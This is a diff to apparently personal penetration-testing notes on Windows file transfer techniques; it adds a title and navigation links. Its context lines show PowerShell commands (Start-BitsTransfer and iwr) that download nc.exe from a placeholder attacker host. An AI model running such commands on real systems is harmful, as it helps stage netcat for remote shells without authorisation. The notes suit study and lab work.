@@ -1,4 +1,5 @@
-
+# Window=========File Transfer Techniques
+> 🏛️ [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
 
 ### 1. SMB File Transfer (Port 445)
 
@@ -145,3 +146,6 @@ Start-BitsTransfer -Source http://<IP>/nc.exe -Destination C:\Temp\nc.exe
 iwr http://<IP>/nc.exe -OutFile nc.exe
 ```
 
+---
+> [!INFO] 🗂️ Navigation
+> 🏛️ Home → [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
